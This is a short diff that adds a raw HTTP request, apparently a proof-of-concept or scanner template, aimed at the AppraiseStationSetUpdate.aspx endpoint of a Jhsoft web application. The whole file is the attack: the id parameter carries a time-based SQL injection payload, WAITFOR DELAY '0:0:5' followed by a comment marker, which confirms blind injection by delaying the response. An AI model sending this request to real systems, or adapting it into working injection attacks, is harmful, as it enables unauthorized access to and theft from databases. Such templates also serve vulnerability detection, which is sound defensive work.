@@ -1,0 +1,6 @@
+GET /c6/Jhsoft.Web.Appraise/AppraiseStationSetUpdate.aspx/?id=1;WAITFOR+DELAY+%270%3A0%3A5%27-- HTTP/1.1
+Host: 
+Accept: */*
+Accept-Encoding: gzip
+Connection: keep-alive
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36
